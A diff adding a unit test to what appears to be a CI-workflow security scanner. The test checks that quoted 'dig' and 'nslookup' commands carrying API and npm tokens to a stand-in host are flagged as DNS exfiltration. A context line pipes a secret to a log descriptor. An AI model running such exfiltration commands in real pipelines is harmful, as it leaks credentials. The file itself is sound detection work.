@@ -256,3 +256,9 @@ test('0.5.29 a DNS command after & runs; &dig= in a URL query does not', () => {
 test('0.5.29 >&3 (a saved log descriptor) is not a file', () => {
   assert.ok(ci('run: |\n  exec 3>&1\n  echo ${{ secrets.KEY }} | base64 >&3\n', '.github/workflows/x.yml').forbidden.includes('secret_to_log'));
 });
+
+test('0.5.29 a quoted DNS command still runs', () => {
+  assert.ok(ci('run: "/usr/bin/dig" $API_TOKEN.x.example\n', '.github/workflows/x.yml').forbidden.includes('dns_exfiltration'));
+  assert.ok(ci("run: 'nslookup' ${{ secrets.NPM_TOKEN }}.x.example\n", '.github/workflows/x.yml').forbidden.includes('dns_exfiltration'));
+  assert.ok(!ci('run: curl "https://x.example/dig" -H "Authorization: $API_TOKEN"\n', '.github/workflows/x.yml').forbidden.includes('dns_exfiltration'));
+});
